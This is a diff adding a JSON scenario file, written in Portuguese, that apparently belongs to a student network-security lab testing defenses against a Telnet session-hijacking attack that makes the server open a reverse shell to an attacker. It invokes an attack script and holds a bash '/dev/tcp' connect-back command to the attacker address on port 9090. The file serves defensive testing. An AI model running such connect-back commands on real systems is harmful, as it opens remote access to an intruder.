@@ -1,0 +1,24 @@
+{
+  "_ajuda": "Reverse shell via hijacking (Pessoa 4, Paulo). ATAQUE MANUAL.",
+  "ataque": "reverse_shell",
+  "responsavel": "Pessoa 4 (Paulo)",
+  "descricao": "Injeta na sessao Telnet um comando que faz o servidor abrir uma shell de volta para o atacante (porta 9090)",
+
+  "perfis": {
+    "unmitigated": "ensaio_telnet",
+    "defended": "ensaio_telnet"
+  },
+
+  "comando": "python3 /ataques/reverse_shell.py --auto --cliente 10.44.10.10 --servidor 10.44.30.10 --atacante 10.44.10.20 --porta 9090",
+
+  "verificar": "docker exec tp4-servidor timeout 3 bash -ec 'exec 3<>/dev/tcp/10.44.10.20/9090'",
+  "metrica": "o servidor conseguiu ligar-se de volta ao atacante na porta 9090 (ataque conseguiu)",
+  "acao_esperada": "drop",
+
+  "antes_s": 10,
+  "duracao_s": 20,
+  "depois_s": 10,
+
+  "_manual": true,
+  "_nota": "Duas defesas: o detetor de hijacking apanha a injecao, e a politica bloqueia a ligacao servidor->atacante (contencao decisiva, qualquer perfil). O verificar da-se como conseguido se a ligacao de volta abrir; se a firewall a travar, o comando falha (returncode != 0) e conta como falha do ataque."
+}
